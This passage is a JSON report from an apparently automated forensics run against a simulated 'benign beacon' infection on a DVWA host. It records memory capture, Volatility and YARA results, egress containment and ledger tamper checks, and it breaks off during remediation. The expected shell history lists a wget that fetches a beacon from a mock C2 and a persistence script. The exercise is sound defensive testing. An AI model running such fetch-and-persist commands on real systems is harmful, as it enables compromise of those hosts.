@@ -1,0 +1,1183 @@
+{
+  "artifacts": {
+    "analysis_dir": "/home/boxd/cases/v127-inc-1/analysis",
+    "case_dir": "/home/boxd/cases/v127-inc-1",
+    "key": "/home/boxd/cases/v127-inc-1/case.key",
+    "pub": "/home/boxd/cases/v127-inc-1/case.pub",
+    "state": "/home/boxd/cases/v127-inc-1/state.json"
+  },
+  "case": "dvwa-beacon-1798646729",
+  "cleanup": {
+    "acquisition_fork_removed": true,
+    "dump_kept": false,
+    "dump_removed_after_analysis": true,
+    "incident_point": "pnt_b60c4e279762ed95c322",
+    "incident_point_removed": true,
+    "machines_left": 2,
+    "networks_left": 1,
+    "points_left": 0
+  },
+  "generated_at": "2026-12-30T16:11:08Z",
+  "host": "twin-b",
+  "ledger": {
+    "anchor": {
+      "checkpoint_hash": "dbed7c9d4e6f49f94c7c23e1a44214e0e91b96dc29825e3897658c6011e66703",
+      "gen_time": "2026-12-30T16:11:07Z",
+      "gen_time_unix": 1798647067,
+      "hash_alg": "sha256",
+      "kind": "rfc3161",
+      "policy_oid": "1.3.6.1.4.1.6449.2.1.1",
+      "query_sha256": "cae1dd274a13d7fd6edeac0e57d6f26cc9f09f6a5b398c7d3b697a62ebe89b0b",
+      "token_bytes": 6636,
+      "token_sha256": "91fcbddcce59067a7f1909bcc3e188e0be77def449afd16c255ea7070edd72af",
+      "tsa_root_sha256": "e793c9b02fd8aa13e21c31228accb08119643b749c898964b1746d46c3d4cbd2",
+      "tsa_subject": "C=GB, ST=Greater London, O=Sectigo Limited, CN=Sectigo Public Time Stamping Signer R37",
+      "tsa_url": "https://timestamp.sectigo.com",
+      "v": 1
+    },
+    "anchor_manifest_path": "/home/boxd/cases/v127-inc-1/checkpoint.anchor.json",
+    "anchor_tsr_path": "/home/boxd/cases/v127-inc-1/checkpoint.tsr",
+    "checkpoint": {
+      "case": "dvwa-beacon-1798646729",
+      "checkpoint_hash": "dbed7c9d4e6f49f94c7c23e1a44214e0e91b96dc29825e3897658c6011e66703",
+      "head_hash": "9c192e607ccb95fdc0c1b1941357026c7690f9f8bed117c5a64051f82d57fa2b",
+      "head_seq": 8,
+      "root": "a87e3342cfd07e83a61a370d2b9748cf6732bc57d4615d4a6b18936818c23172",
+      "sig": "b0a6fc9299fbe5fbf2593d26858d2631b7fa0f05fe4cc8306e0193b03f80c685516e090a327ec6953ffa35abfdf6cdbf85a3fee0aacf0371a7a9760c2f2c0605",
+      "time": "2026-12-30T16:11:07Z",
+      "tree_size": 9,
+      "v": 1
+    },
+    "checkpoint_path": "/home/boxd/cases/v127-inc-1/checkpoint.json",
+    "entries": 9,
+    "ledger_path": "/home/boxd/cases/v127-inc-1/ledger.jsonl",
+    "tamper_checks": {
+      "tamper_detected": true,
+      "tamper_failure": {
+        "code": "payload_hash_mismatch",
+        "line": 2,
+        "message": "payload was modified after sealing (recomputed ce08ece81e065c7cafa35f41c6e153d6c97e8acb2c58db1d2728a66e5f059041 != recorded 4e628ba4eb5c069ba03a988749f15bdb67f0d26d27b175ec9efc04ed769bf75a)",
+        "seq": 1
+      },
+      "tampered_ledger": "/home/boxd/cases/v127-inc-1/tamper/ledger-tampered.jsonl",
+      "tampered_line": 2,
+      "truncated_ledger": "/home/boxd/cases/v127-inc-1/tamper/ledger-truncated.jsonl",
+      "truncation_detected": true,
+      "truncation_failure": {
+        "code": "tail_truncation",
+        "line": null,
+        "message": "tail truncation: ledger has 8 entries (last seq 7), checkpoint commits to 9 entries (missing seq 8..8)",
+        "seq": 8
+      }
+    },
+    "verify": {
+      "anchor": {
+        "checkpoint_hash": "dbed7c9d4e6f49f94c7c23e1a44214e0e91b96dc29825e3897658c6011e66703",
+        "gen_time": "2026-12-30T16:11:07Z",
+        "gen_time_unix": 1798647067,
+        "hash_alg": "sha256",
+        "kind": "rfc3161",
+        "manifest_checked": true,
+        "policy_oid": "1.3.6.1.4.1.6449.2.1.1",
+        "token_bytes": 6636,
+        "token_sha256": "91fcbddcce59067a7f1909bcc3e188e0be77def449afd16c255ea7070edd72af",
+        "tsa_root_sha256": "e793c9b02fd8aa13e21c31228accb08119643b749c898964b1746d46c3d4cbd2",
+        "tsa_subject": "C=GB, ST=Greater London, O=Sectigo Limited, CN=Sectigo Public Time Stamping Signer R37"
+      },
+      "anchor_manifest_path": "/home/boxd/cases/v127-inc-1/checkpoint.anchor.json",
+      "anchor_tsr_path": "/home/boxd/cases/v127-inc-1/checkpoint.tsr",
+      "anchored": true,
+      "case": "dvwa-beacon-1798646729",
+      "checkpoint_tree_size": 9,
+      "entries": 9,
+      "exit_code": 0,
+      "externally_anchored": true,
+      "failure": null,
+      "head_hash": "9c192e607ccb95fdc0c1b1941357026c7690f9f8bed117c5a64051f82d57fa2b",
+      "key_fp": "f3ee59f0d7b55aae",
+      "merkle_root": "a87e3342cfd07e83a61a370d2b9748cf6732bc57d4615d4a6b18936818c23172",
+      "ok": true,
+      "pubkey": "32ddb5575b7077cff8557b5007f5b724ee652126d1c0cfd5cc238204bc32e252",
+      "warnings": []
+    }
+  },
+  "pass": true,
+  "preflight": {
+    "mock_c2": {
+      "ip": "10.64.0.2",
+      "machine_id": "mch_c84436e81fc27930777d",
+      "name": "p1-c2",
+      "network": "p1-open",
+      "phase": "running",
+      "port": 4444,
+      "tcp_connect_from_host": "ok"
+    },
+    "preflight_ok": true,
+    "rules_path": "scenario/rules/twin_beacon.yar",
+    "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+    "rules_sha256_matches_p1_recorded": false,
+    "rules_sha256_matches_repo_recorded": true,
+    "scenario_rules_sha_match": true,
+    "victim": {
+      "beacon_pid": "13433",
+      "beacon_process": "beacon",
+      "beacon_sha256": "fcd55dbed13ded90cd92d7145471076013b10c70a3f1bc823722f9ab6030d976",
+      "cron_sha256": "c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49",
+      "guest_transport": "ssh",
+      "health_url": "http://10.64.0.3:8080/login.php",
+      "http_from_host": "200",
+      "ip": "10.64.0.3",
+      "machine_id": "mch_e3a0cc122a204b0d4f2f",
+      "name": "p1-victim",
+      "phase": "running",
+      "scenario_beacon_sha_match": false,
+      "scenario_cron_sha_match": true
+    }
+  },
+  "scenario": "dvwa-beacon",
+  "scenario_label": "controlled scenario on EFI Debian 13 victim — benign beacon, mock C2, DVWA, never real malware",
+  "stages": {
+    "acquire": {
+      "copyout_ms": 9158,
+      "coverage": {
+        "bytes_emitted": 2143334400,
+        "coverage": "every_byte_of_system_ram_including_zero_pages",
+        "headers_bytes": 96,
+        "kcore_segments": [
+          [
+            4096,
+            655359
+          ],
+          [
+            1048576,
+            2131685375
+          ],
+          [
+            1176502272,
+            1222836223
+          ],
+          [
+            2134896640,
+            2146942975
+          ]
+        ],
+        "omitted_nonzero": false,
+        "omitted_ranges_count": 0,
+        "record_count": 3,
+        "system_ram_bytes": 2143334400,
+        "system_ram_ranges": [
+          [
+            4096,
+            655359
+          ],
+          [
+            1048576,
+            2131685375
+          ],
+          [
+            2134896640,
+            2146942975
+          ]
+        ],
+        "zero_chunks_elided_count": 0
+      },
+      "coverage_bytes": 1128,
+      "coverage_ok": true,
+      "coverage_path": "/home/boxd/cases/v127-inc-1/evidence/coverage.json",
+      "coverage_sha256": "d506c5c4de732c8a60a56ce7103b24448a88807913faa933f115dbf720ce9dc3",
+      "dump_path": "/home/boxd/cases/v127-inc-1/evidence/mem.lime",
+      "ended_at": "2026-12-30T16:07:03Z",
+      "fork_id": "mch_f8c9fa86f99c56e069d4",
+      "full_zero": true,
+      "guest_ready_ms": 199,
+      "guest_transport": "ssh",
+      "hash_match": true,
+      "in_fork_path": "/var/tmp/mem-twin.lime",
+      "inspect_path": "/home/boxd/cases/v127-inc-1/evidence/inspect.json",
+      "inspect_sha256": "d3358970c4315ff24b1377eee6a2857e74838aae31163b19cc5ef1497bad415c",
+      "la57_flag": false,
+      "la57_lines": 0,
+      "ledger": {
+        "entry_hash": "8621b1dde8eec9cbe497901a7c5bb4642099960934fa35cec68aaa363e4c6f0a",
+        "kind": "acquisition",
+        "payload_hash": "cce062a88e34683c9e7069743addf9d682fb5bd7689a5dfc9e8f07545fa64faf",
+        "seq": 4
+      },
+      "marker_counts": {
+        "TWINPROV_6a8ef20d5770754f3377522ab8f41257": 7
+      },
+      "marker_occurrences": 7,
+      "marker_token": "TWINPROV_6a8ef20d5770754f3377522ab8f41257",
+      "memcap_sha256": "1507377d85f362a92abaf0942c07bc4ad43813c1a2bdaf2eeed8f0746923f74f",
+      "other_marker_occurrences": 0,
+      "other_markers_checked": 0,
+      "other_markers_found": [],
+      "point_id": "pnt_b60c4e279762ed95c322",
+      "point_in_time_ok": true,
+      "post_marker_absent": true,
+      "post_marker_occurrences": 0,
+      "post_marker_sha256": "05970c7491497d47ee6db38dd9a5e7a33bf69c3bd0f636bc9e30e5543fdd5991",
+      "post_marker_written_at": "2026-12-30T16:05:33Z",
+      "pre_marker_occurrences": 7,
+      "pre_marker_ok": true,
+      "pre_marker_sha256": "f3629a1d8e48e1fd26924fcac99c9ebcc525f17d8c2d2fa1cd97e7309753feef",
+      "proc_version": "Linux version 6.12.122+deb13-cloud-amd64 (debian-kernel@lists.debian.org) (x86_64-linux-gnu-gcc-14 (Debian 14.2.0-19) 14.2.0, GNU ld (GNU Binutils for Debian) 2.44) #1 SMP PREEMPT_DYNAMIC Debian 6.12.122-1 (2026-12-15)",
+      "provenance_marker_ok": true,
+      "sha256_in_fork": "a996a63b3bd9133d5c116e44408c3900c6eb592cdb0c13b81d6f444eb85aa7f3",
+      "sha256_out_of_fork": "a996a63b3bd9133d5c116e44408c3900c6eb592cdb0c13b81d6f444eb85aa7f3",
+      "size_bytes": 2143334496,
+      "size_in_fork_bytes": 2143334496,
+      "source": "/proc/kcore",
+      "started_at": "2026-12-30T16:06:22Z",
+      "tool": "twin-memcap",
+      "tool_sha256": "1507377d85f362a92abaf0942c07bc4ad43813c1a2bdaf2eeed8f0746923f74f",
+      "tool_size_bytes": 929160,
+      "tool_version": "1.0.0",
+      "upload_ms": 458,
+      "wall_ms": 41204,
+      "worker": "worker-0"
+    },
+    "analyze": {
+      "analyst_location": "boxd-host (twin-b); analysis ran on the host, not an isolated analyst OCI machine",
+      "analyst_machine_id": "twin-b",
+      "banner_match": true,
+      "dump_path": "/home/boxd/cases/v127-inc-1/evidence/mem.lime",
+      "dump_sha256": "a996a63b3bd9133d5c116e44408c3900c6eb592cdb0c13b81d6f444eb85aa7f3",
+      "dump_size_bytes": 2143334496,
+      "findings": {
+        "banner": "0x6d5c4a8\tLinux version 6.12.122+deb13-cloud-amd64 (debian-kernel@lists.debian.org) (x86_64-linux-gnu-gcc-14 (Debian 14.2.0-19) 14.2.0, GNU ld (GNU Binutils for Debian) 2.44) #1 SMP PREEMPT_DYNAMIC Debian 6.12.122-1 (2026-12-15)",
+        "banner_expect": "Linux version 6.12.122+deb13-cloud-amd64",
+        "banner_match": true,
+        "bash_expect": [
+          "wget -qO /tmp/beacon http://10.64.0.2:4444/beacon",
+          "bash /tmp/persistence.sh",
+          "/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log",
+          "cat /etc/cron.d/twin-beacon"
+        ],
+        "bash_match": true,
+        "bash_rows": 8,
+        "ground_truth_evaluated": true,
+        "ground_truth_match": true,
+        "header_only_guard": true,
+        "malfind_expected": "empty",
+        "malfind_match": true,
+        "malfind_rows": 0,
+        "pslist_expect": [
+          "beacon",
+          "apache2",
+          "mariadbd"
+        ],
+        "pslist_match": true,
+        "pslist_rows": 109,
+        "sockstat_expect": [],
+        "sockstat_match": null,
+        "sockstat_rows": 233,
+        "yara_agreement": true,
+        "yara_match": true,
+        "yara_rule_expect": "Twin_Benign_Beacon_Strings",
+        "yara_rule_hits": 1,
+        "yara_rules_matched": [
+          "Twin_Benign_Beacon_Strings"
+        ],
+        "yara_string_hits": 70,
+        "yara_strings_expect": [
+          "TWIN_BENIGN_BEACON_MARKER_7f3a9c",
+          "TWIN-BENIGN-BEACON v1"
+        ],
+        "yara_x_match": true,
+        "yara_x_rule_hits": 1,
+        "yara_x_rules_matched": [
+          "Twin_Benign_Beacon_Strings"
+        ],
+        "yara_x_string_hits": 70
+      },
+      "isf_file": "6.12.122+deb13-cloud-amd64.json",
+      "isf_sha256": "dff0c8ea8c075b4502d333caa4f2687e3250f7c83ec25c32c00bfefc730670b3",
+      "ledger": {
+        "entry_hash": "2b2f2568cb4db93ddb337c0898f45a3abe519ff2f292af7e252bfa95c7382d40",
+        "kind": "analysis",
+        "payload_hash": "cf542176406ae9b17605475f20765154f507e6ed5465a58ce998a6596c1428d8",
+        "seq": 5
+      },
+      "output_sha256": "938513c30fc2e883bae1f79f0eba2bb141a8072a17eecd73e585569a5b44164f",
+      "outputs": [
+        {
+          "bytes": 1196,
+          "file": "banners.txt",
+          "sha256": "8cbaddddc7faa19155d61b2cf09f3af95f2d7d1ff9cbc27198c32ccb2b38360b"
+        },
+        {
+          "bytes": 790,
+          "file": "bash.txt",
+          "sha256": "443572e205b082162eb0c20cced7ff19e44fdf7c65088475796f86ec4e0a9800"
+        },
+        {
+          "bytes": 97,
+          "file": "malfind.txt",
+          "sha256": "d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72"
+        },
+        {
+          "bytes": 4629,
+          "file": "psaux.txt",
+          "sha256": "d4a5dc423085c850f3eae74472455d50cd0c0b4cce38f9a366dc908ed0fb93c5"
+        },
+        {
+          "bytes": 9500,
+          "file": "pslist.txt",
+          "sha256": "8de4c2fa6a4f91388e7aa977aa6cd8e018d8950a62a2d55e737281d2aeb031b6"
+        },
+        {
+          "bytes": 26722,
+          "file": "sockstat.txt",
+          "sha256": "9cd6270428123270ab8239ccccea5bad0d5c5eefec43e7337677847d8f85d90b"
+        },
+        {
+          "bytes": 3361,
+          "file": "yara.txt",
+          "sha256": "1958b36ae179f9cf030ee8f04af4ead021567aab53270be83b9cd8cccf8c4781"
+        },
+        {
+          "bytes": 9677,
+          "file": "yara_x.json",
+          "sha256": "54854b42ea56916ac0e16362bcea267e1293bd4f16d6cf1b2cc5532dffae3219"
+        }
+      ],
+      "path": "efi-stock",
+      "peak_rss_kb": 2114148,
+      "plugin_errors": [],
+      "plugin_results": [
+        {
+          "max_rss_kb": 323024,
+          "output_bytes": 1196,
+          "output_file": "banners.txt",
+          "output_sha256": "8cbaddddc7faa19155d61b2cf09f3af95f2d7d1ff9cbc27198c32ccb2b38360b",
+          "plugin": "banners",
+          "rc": 0,
+          "rows": 5,
+          "wall_ms": 13503
+        },
+        {
+          "max_rss_kb": 510200,
+          "output_bytes": 9500,
+          "output_file": "pslist.txt",
+          "output_sha256": "8de4c2fa6a4f91388e7aa977aa6cd8e018d8950a62a2d55e737281d2aeb031b6",
+          "plugin": "linux.pslist",
+          "rc": 0,
+          "rows": 109,
+          "wall_ms": 5260
+        },
+        {
+          "max_rss_kb": 509508,
+          "output_bytes": 4629,
+          "output_file": "psaux.txt",
+          "output_sha256": "d4a5dc423085c850f3eae74472455d50cd0c0b4cce38f9a366dc908ed0fb93c5",
+          "plugin": "linux.psaux",
+          "rc": 0,
+          "rows": 109,
+          "wall_ms": 5151
+        },
+        {
+          "max_rss_kb": 510504,
+          "output_bytes": 790,
+          "output_file": "bash.txt",
+          "output_sha256": "443572e205b082162eb0c20cced7ff19e44fdf7c65088475796f86ec4e0a9800",
+          "plugin": "linux.bash",
+          "rc": 0,
+          "rows": 8,
+          "wall_ms": 4917
+        },
+        {
+          "max_rss_kb": 795284,
+          "output_bytes": 26722,
+          "output_file": "sockstat.txt",
+          "output_sha256": "9cd6270428123270ab8239ccccea5bad0d5c5eefec43e7337677847d8f85d90b",
+          "plugin": "linux.sockstat",
+          "rc": 0,
+          "rows": 233,
+          "wall_ms": 14110
+        },
+        {
+          "max_rss_kb": 843312,
+          "output_bytes": 97,
+          "output_file": "malfind.txt",
+          "output_sha256": "d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72",
+          "plugin": "linux.malfind",
+          "rc": 0,
+          "rows": 0,
+          "wall_ms": 28768
+        }
+      ],
+      "plugins": [
+        "banners",
+        "linux.pslist",
+        "linux.psaux",
+        "linux.bash",
+        "linux.sockstat",
+        "linux.malfind"
+      ],
+      "point_id": "pnt_b60c4e279762ed95c322",
+      "rules_file": "twin_beacon.yar",
+      "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+      "volatility_version": "2.28.2",
+      "wall_ms": 74540,
+      "yara": {
+        "binary": "/home/boxd/bin/yara",
+        "binary_sha256": "ddb0887c8c5904b59d31f2d0ac4e3b758d4b54d3903527427b6cf64d2ecfa704",
+        "max_rss_kb": 2107236,
+        "output_file": "yara.txt",
+        "output_sha256": "1958b36ae179f9cf030ee8f04af4ead021567aab53270be83b9cd8cccf8c4781",
+        "rc": 0,
+        "rule_hits": 1,
+        "rules_matched": [
+          "Twin_Benign_Beacon_Strings"
+        ],
+        "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+        "string_hits": 70,
+        "version": "4.6.0",
+        "wall_ms": 2533
+      },
+      "yara_x": {
+        "agreement": true,
+        "binary": "/home/boxd/bin/yr",
+        "binary_sha256": "5f50312c9f838956eff6c394fdcc6b684c9f4c50718e8086baccbb79871644f3",
+        "max_rss_kb": 2114148,
+        "output_bytes": 9677,
+        "output_file": "yara_x.json",
+        "output_sha256": "54854b42ea56916ac0e16362bcea267e1293bd4f16d6cf1b2cc5532dffae3219",
+        "rc": 0,
+        "rule_hits": 1,
+        "rules_matched": [
+          "Twin_Benign_Beacon_Strings"
+        ],
+        "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+        "string_hits": 70,
+        "version": "1.25.0",
+        "wall_ms": 273
+      }
+    },
+    "capture": {
+      "boot_id": "37df296e-d4da-4b80-a2ea-e15d04a9242d",
+      "capture_pause_ms": 5,
+      "disks": [
+        {
+          "disk": "dsk_f4b4728f5be760c6a2f9",
+          "name": "boot"
+        },
+        {
+          "disk": "dsk_bcff357f435e823e98a3",
+          "name": "seed"
+        }
+      ],
+      "event_anchor": {
+        "events_seen": 9,
+        "first_at": 106,
+        "last_at": 139,
+        "last_what": "changed",
+        "source": "vx cluster events --json"
+      },
+      "guard": {
+        "held_guard": {
+          "checked": true,
+          "machines": 2,
+          "path": "/var/lib/virtax/worker/held.json",
+          "region_collisions": 0,
+          "target_regions": 1,
+          "target_unsure": false
+        },
+        "host_module_reloads": 0,
+        "one_marked_machine_per_worker": true,
+        "other_marked_running": [],
+        "running_machines": 2
+      },
+      "guest_transport": "ssh",
+      "ledger": {
+        "entry_hash": "546b0d4b3b2f31b0294ea7438a12757a41cdad6cc2fc33ae881ef313c9ef412b",
+        "kind": "point.captured",
+        "payload_hash": "4e628ba4eb5c069ba03a988749f15bdb67f0d26d27b175ec9efc04ed769bf75a",
+        "seq": 1
+      },
+      "made": "2026-12-30T16:05:30.534473812Z",
+      "marker_file": "/dev/shm/twin-provenance-TWINPROV_6a8ef20d5770754f3377522ab8f41257",
+      "marker_fstype": "tmpfs",
+      "marker_pid": 13516,
+      "marker_planted": true,
+      "marker_readback_ok": true,
+      "marker_sha256": "93c8921237c8c3594753bff9a81168f259a871801e8a9f7634dcd3f7e3854507",
+      "marker_token": "TWINPROV_6a8ef20d5770754f3377522ab8f41257",
+      "name": "incident-1798646729",
+      "of_machine": "mch_e3a0cc122a204b0d4f2f",
+      "pinned": {
+        "on": [
+          "worker-0"
+        ],
+        "workers": 1
+      },
+      "pinned_wait_ms": 8401,
+      "point_id": "pnt_b60c4e279762ed95c322",
+      "point_ready_ms": 1644,
+      "point_wait_call_ms": 1639,
+      "post_marker_file": "/dev/shm/twin-witness-post-TWINPOST_f01adb8f72caa7290e277cec8f1cf922212ce66af95eeee29fabf37dba3baede",
+      "post_marker_pid": 13584,
+      "post_marker_planted": true,
+      "post_marker_sha256": "05970c7491497d47ee6db38dd9a5e7a33bf69c3bd0f636bc9e30e5543fdd5991",
+      "post_marker_written_at": "2026-12-30T16:05:33Z",
+      "pre_marker_file": "/dev/shm/twin-witness-pre-TWINPRE_29fa2ab823575b15804ba95b05e43c9c42befde6a288c9be23f48149a16ac15f",
+      "pre_marker_pid": 13559,
+      "pre_marker_planted": true,
+      "pre_marker_sha256": "f3629a1d8e48e1fd26924fcac99c9ebcc525f17d8c2d2fa1cd97e7309753feef",
+      "ready": true,
+      "shape": {
+        "cpus": 2,
+        "devices": [
+          {
+            "disk": "dsk_8e5ef5e09685a842cd8c",
+            "kind": "block",
+            "name": "boot"
+          },
+          {
+            "disk": "dsk_36287f3383aa72d8d42c",
+            "kind": "block",
+            "name": "seed"
+          },
+          {
+            "address": "10.64.0.3",
+            "egress": true,
+            "kind": "net",
+            "name": "eth0",
+            "names": [],
+            "network": "net_3cfa2659657edaad93fb"
+          }
+        ],
+        "kind": "efi",
+        "memory": 2147483648,
+        "most": {
+          "cpus": 2,
+          "memory": 2147483648
+        }
+      },
+      "uptime_s": 114,
+      "worker": "worker-0"
+    },
+    "contain": {
+      "beacon_pid_after": "13433",
+      "beacon_pid_before": "13433",
+      "beacon_process": "beacon",
+      "c2_hits_during": 5,
+      "c2_machine_id": "mch_c84436e81fc27930777d",
+      "check_output_sha256": "1712276306d015f6b5344aa1dfeead28ac6c07b4604f7caa73549a45e1d51d4d",
+      "checks": {
+        "contained": {
+          "beacon_pid": "13433",
+          "c2_hits_during": 5,
+          "curl_raw": "http=000 rc=28",
+          "curl_result": "blocked_timeout",
+          "dns_raw": "",
+          "dns_rc": 2,
+          "dns_result": "nxdomain",
+          "egress": "none",
+          "local_health": "allowed_http_200",
+          "local_health_raw": "http=200 rc=0",
+          "original_http_health": "200",
+          "original_still_running": true,
+          "peer_c2_to_victim_http": "200",
+          "peer_victim_to_c2": "ok",
+          "phase": "running",
+          "same_network_peer_reachable": true
+        },
+        "pre": {
+          "beacon_pid": "13433",
+          "curl_raw": "http=301 rc=0",
+          "curl_result": "allowed",
+          "dns_raw": "2606:4700:10::ac42:93f3 example.com 2606:4700:10::6814:179a example.com",
+          "dns_rc": 0,
+          "dns_result": "resolved",
+          "egress": "all",
+          "local_health": "allowed_http_200",
+          "local_health_raw": "http=200 rc=0",
+          "peer_c2_to_victim_http": "200",
+          "peer_victim_to_c2": "ok"
+        },
+        "restore": {
+          "egress_restored": "all",
+          "restore_curl_raw": "http=301 rc=0",
+          "restore_curl_result": "allowed",
+          "restore_dns_raw": "2606:4700:10::6814:179a example.com 2606:4700:10::ac42:93f3 example.com",
+          "restore_dns_rc": 0,
+          "restore_dns_result": "resolved",
+          "restore_ms": 7,
+          "restore_ok": true
+        }
+      },
+      "contained_ok": true,
+      "curl_result": "blocked_timeout",
+      "dns_probe": "resolvectl flush-caches + getent hosts example.com",
+      "dns_result": "nxdomain",
+      "egress_after": "none",
+      "egress_before": "all",
+      "egress_initial": "all",
+      "egress_restored": true,
+      "event_anchor": {
+        "events_seen": 3,
+        "first_at": 269,
+        "last_at": 271,
+        "last_what": "changed",
+        "source": "vx cluster events --json"
+      },
+      "external_url": "http://1.1.1.1/",
+      "flip_ms": 4,
+      "guest_transport": "ssh",
+      "isolate_checks": null,
+      "isolate_ok": null,
+      "isolate_requested": false,
+      "lateral_isolation": false,
+      "ledger": {
+        "entry_hash": "ceb206f8deacad3414fd964071da15fa897fb46b5625bc0512420ebe5b89c0d4",
+        "kind": "containment",
+        "payload_hash": "1ef4fc46501258111c563c179fe4addc59439345296420467c5671e2b0bf6b73",
+        "seq": 7
+      },
+      "local_health_url": "http://127.0.0.1:8080/login.php",
+      "machine_id": "mch_e3a0cc122a204b0d4f2f",
+      "machine_ip": "10.64.0.3",
+      "net": "eth0",
+      "original_http_health": "200",
+      "original_still_running": true,
+      "outbound_only": true,
+      "pass": true,
+      "pre_ok": true,
+      "reset_to_all_before_trial": false,
+      "restore_network": null,
+      "restore_requested": true,
+      "same_network_peer_reachable": true,
+      "scope_statement": "vx machine egress <machine> eth0 --none cuts outbound internet only (per net device): curl to the internet times out and external DNS returns NXDOMAIN; it does NOT isolate the machine from same-network peers (they stay reachable in both directions) — use a separate network or unplug/network move for lateral isolation",
+      "verified_at": "2026-12-30T16:09:11Z"
+    },
+    "fork_acquisition": {
+      "address": "10.64.0.4",
+      "allow_cold_fallback": false,
+      "allow_non_none": false,
+      "boot_disk_id": "dsk_f4b4728f5be760c6a2f9",
+      "branch_check_ms": 1270,
+      "branch_token_found_in_fork": true,
+      "branch_token_found_in_original": false,
+      "branch_token_planted": true,
+      "branch_token_sha256": "34f4efe31a2468d32cda03e46fdf6aa6f2394791c73f6a770d21efeb5c54b85e",
+      "branch_token_unique": true,
+      "cold_fallback_authorized": false,
+      "control_plane_eth0_egress": false,
+      "disk_copy_id": "dsk_ca93555612bf21e7a105",
+      "disk_copy_ids": {
+        "boot": "dsk_ca93555612bf21e7a105",
+        "seed": "dsk_502090570522f0465c51"
+      },
+      "disk_copy_ms": 15,
+      "egress": "eth0=none",
+      "event_anchor": {
+        "events_seen": 3,
+        "first_at": 160,
+        "last_at": 162,
+        "last_what": "machine-phase",
+        "source": "vx cluster events --json"
+      },
+      "guest_ready_ms": 1516,
+      "guest_transport": "ssh",
+      "isolation_checks": {
+        "dns_example_com": "FAIL",
+        "gateway": "10.64.0.1",
+        "gateway_ping": "FAIL",
+        "gateway_tcp_22": "FAIL",
+        "gateway_tcp_443": "FAIL",
+        "gateway_tcp_80": "FAIL",
+        "local_service": "OK HTTP/1.1 200 OK",
+        "peer_10.64.0.2:4444": "FAIL",
+        "tcp_1.1.1.1:443": "FAIL",
+        "tcp_1.1.1.1:80": "FAIL"
+      },
+      "ledger": {
+        "entry_hash": "f724cf9d6a8ae49cf1f0c663bb00426ee319bd3199a81fae6a984f84a93c2431",
+        "kind": "fork.created",
+        "payload_hash": "afe5c50c7d9dff42b783e7b244c6adb592411ff819ac67c130bf88bee78e127b",
+        "seq": 3
+      },
+      "network_created": true,
+      "network_fresh": true,
+      "network_id": "net_2890fed380b7db2b6d1c",
+      "network_member_ids": [
+        "mch_f8c9fa86f99c56e069d4"
+      ],
+      "network_members": 1,
+      "network_name": "twin-acq-iso-1798646729",
+      "original_checked": true,
+      "point_id": "pnt_b60c4e279762ed95c322",
+      "point_proof_checked": true,
+      "point_proof_memory_resumed": true,
+      "point_proof_ok": true,
+      "public_port_count": 0,
+      "public_ports": [],
+      "sibling_discovery_ok": true,
+      "siblings_checked": 0,
+      "siblings_with_token": [],
+      "start_latency_ms": 104,
+      "twin_id": "mch_f8c9fa86f99c56e069d4",
+      "worker": "worker-0"
+    },
+    "point_proof": {
+      "allow_cold_fallback": false,
+      "boot_id": "37df296e-d4da-4b80-a2ea-e15d04a9242d",
+      "boot_id_matches": true,
+      "cold_fallback": false,
+      "cold_fallback_authorized": false,
+      "disk_copies_removed": true,
+      "disk_copy_ids": {
+        "boot": "dsk_f682020ba1bab7563e7e",
+        "seed": "dsk_d35e101d569bbd4e2e8b"
+      },
+      "disk_copy_ms": 16,
+      "egress": "eth0=none",
+      "egress_probe_ok": true,
+      "failure_reason": "",
+      "fork_ms": 144,
+      "guest_ready_ms": 1445,
+      "guest_transport": "ssh",
+      "isolation_checks": {
+        "dns_example_com": "FAIL",
+        "gateway": "10.64.0.1",
+        "gateway_ping": "FAIL",
+        "gateway_tcp_22": "FAIL",
+        "gateway_tcp_443": "FAIL",
+        "gateway_tcp_80": "FAIL",
+        "local_service": "SKIPPED",
+        "tcp_1.1.1.1:443": "FAIL",
+        "tcp_1.1.1.1:80": "FAIL"
+      },
+      "ledger": {
+        "entry_hash": "f46b58370d83c17a7e3c6c96cba628f560fafb72e9da00462fe3d26e6ce94f59",
+        "kind": "point.proof",
+        "payload_hash": "4d27b69fb87a2723c2fb514f4946528ad5e0342b5ccc4acb616e83ccd54217fd",
+        "seq": 2
+      },
+      "marker_file": true,
+      "marker_present": true,
+      "marker_process": true,
+      "marker_sha256": "93c8921237c8c3594753bff9a81168f259a871801e8a9f7634dcd3f7e3854507",
+      "memory_resumed": true,
+      "ms": 20236,
+      "network_fresh": true,
+      "network_id": "net_052d07b1a760053a75df",
+      "network_members": 1,
+      "network_name": "twin-proof-iso-1798646729",
+      "network_removed": true,
+      "of_machine": "mch_e3a0cc122a204b0d4f2f",
+      "point_boot_id": "37df296e-d4da-4b80-a2ea-e15d04a9242d",
+      "point_id": "pnt_b60c4e279762ed95c322",
+      "point_uptime_s": 114,
+      "proof_fork_id": "mch_a296da0cd2e6102f97f9",
+      "proof_fork_removed": true,
+      "proof_ms": 20236,
+      "proof_ok": true,
+      "proof_skipped": false,
+      "proven_at": "2026-12-30T16:06:01Z",
+      "public_port_count": 0,
+      "teardown_ok": true,
+      "uptime_ok": true,
+      "uptime_s": 129
+    },
+    "remediate": {
+      "egress_rules": {
+        "fix": "eth0=none",
+        "proof": "eth0=none",
+        "unpatched": "eth0=none"
+      },
+      "event_anchor": {
+        "events_seen": 42,
+        "first_at": 272,
+        "last_at": 371,
+        "last_what": "network-removed",
+        "source": "vx cluster events --json"
+      },
+      "fix_fork_id": "mch_e42c74b9356f8a98b8ec",
+      "fix_fork_ip": "10.64.0.4",
+      "fix_fork_ms": 121,
+      "guest_transport": "auto",
+      "ledger": {
+        "entry_hash": "9c192e607ccb95fdc0c1b1941357026c7690f9f8bed117c5a64051f82d57fa2b",
+        "kind": "remediation",
